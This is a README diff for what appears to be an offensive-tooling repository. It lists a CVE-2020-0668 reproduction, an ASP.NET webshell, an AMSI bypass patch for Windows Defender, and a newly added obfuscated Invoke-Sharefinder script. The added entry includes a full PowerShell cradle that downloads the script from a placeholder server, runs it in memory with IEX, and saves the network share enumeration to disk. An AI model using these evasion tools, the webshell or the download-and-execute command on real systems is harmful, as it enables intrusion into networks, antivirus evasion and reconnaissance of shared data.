@@ -90,4 +90,5 @@ Most of the stuff here is far from fancy or the best solution possible, sorry :(
 * systracing_cve-2020-0668.txt: Steps to reproduce CVE-2020-0668.
 * webshell.aspx: ASP.NET webshell. A defined "AUTHKEY" is required to interact with it (line 8).
 * remote_patch_updated.zip: AMSI patch for updated Windows Defender. ZIP password: amsi
-
+* ifs-obf.ps1: Invoke-Sharefinder obfuscated by Pyfuscation.
+	* `IEX (New-Object Net.WebClient).DownloadString("https://<SERVER>/ifs-obf.ps1"); Ronald -CTegNIcC99 -Verbose | Out-File -Encoding ascii C:\folder\shares.txt`
